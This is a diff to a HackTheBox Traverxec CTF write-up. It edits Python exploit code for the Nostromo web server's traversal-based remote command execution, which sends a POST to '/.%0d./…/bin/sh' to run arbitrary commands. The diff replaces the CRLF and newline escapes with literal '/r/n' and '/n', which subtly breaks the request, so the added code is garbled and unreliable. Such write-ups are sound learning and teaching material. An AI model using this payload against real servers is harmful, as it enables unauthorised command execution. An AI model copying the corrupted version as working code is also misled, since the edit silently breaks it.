@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Traverxec HackTheBox Easy Linux machine writeup covering Nostromo
   exploitation, abusing Nostromo HomeDirs Configuration, and Exploiting
@@ -122,9 +122,9 @@ else:
 URL = "/.%0d./.%0d./.%0d./.%0d./bin/sh HTTP/1.0"
 
 # Build and encode the payload
-payload = (f"POST {URL}\r\n"
-           "Content-Length: 1\r\n\r\n"
-           f"echo\necho\n{COMMAND} 2>&1").encode()
+payload = (f"POST {URL}/r/n"
+           "Content-Length: 1/r/n/r/n"
+           f"echo/necho/n{COMMAND} 2>&1").encode()
 
 # Create the socket and send the payload
 s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
